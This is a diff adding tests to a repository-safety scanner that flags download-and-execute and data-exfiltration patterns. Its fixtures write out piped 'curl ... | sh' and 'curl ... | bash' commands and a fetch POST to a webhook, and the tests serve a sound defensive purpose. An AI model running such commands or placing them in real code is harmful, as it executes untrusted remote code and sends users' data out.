@@ -110,3 +110,34 @@ test("badges, link previews and repository pages read the stored check and never
   assert.match(result, /\/badge\/safe\/\$\{report\.repo\}\.svg/);
   assert.match(result, /report\.verdict !== "red-flags"/, "no badge offer for a repository with red flags");
 });
+
+test("the most severe findings survive the per-kind cap, and the counts include every finding", () => {
+  // Six low-severity install-text matches in a README come first in file order; a real one in code comes last.
+  const readme = Array.from({ length: 6 }, (_, i) => `step ${i}: curl -fsSL https://example.com/i${i}.sh | bash`).join("\n");
+  const r = repo({ "README.md": readme, "z/run.sh": "curl -s https://198.51.100.7/x.sh | sh" });
+  const kept = r.findings.filter(f => f.id.startsWith("download-exec"));
+  assert.equal(kept.length, 4);
+  assert.equal(kept[0].severity, "medium", "the code finding is kept ahead of the docs ones");
+  assert.equal(kept[0].file, "z/run.sh");
+  assert.equal(r.counts.low, 6, "counts cover every finding, not just the ones shown");
+});
+
+test("a very long line (a packed bundle) is read, not skipped, and the excerpt shows the match", () => {
+  const packed = "var a=1;".repeat(6_000) + `fetch("${WEBHOOK}",{method:"POST",body:x});` + "var b=2;".repeat(6_000);
+  const r = repo({ "app.js": packed });
+  const exfil = r.findings.find(f => f.id.startsWith("exfil"));
+  assert.ok(exfil, "a webhook in the middle of a 96 KB line is found");
+  assert.equal(exfil.line, 1);
+  assert.match(exfil.excerpt!, /discord/);
+  const many = Array.from({ length: 25_000 }, () => "x();").join("\n") + `\nfetch("${WEBHOOK}")`;
+  assert.ok(repo({ "big.js": many }).findings.some(f => f.id.startsWith("exfil")), "lines after the 20,000th are read too");
+});
+
+test("the fetcher marks oversized code files as not checked and lets the lockfile go before the repository's own code", () => {
+  const fetcher = readFileSync(new URL("../src/lib/repo-safety-fetch.ts", import.meta.url), "utf8");
+  assert.match(fetcher, /size \?\? 0\) > MAX_FILE_BYTES && SAFETY_FILE\.test/);
+  assert.match(fetcher, /partial: archive\.truncated \|\| skipped/);
+  const lockPriority = Number(/file === "package-lock\.json" \? (\d+) :/.exec(fetcher)?.[1]);
+  assert.ok(lockPriority > safetyPriority("src/index.js") && lockPriority > safetyPriority("index.js"), "own code is kept over the lockfile");
+  assert.ok(lockPriority < safetyPriority("node_modules/x/index.js"), "vendored code goes first");
+});
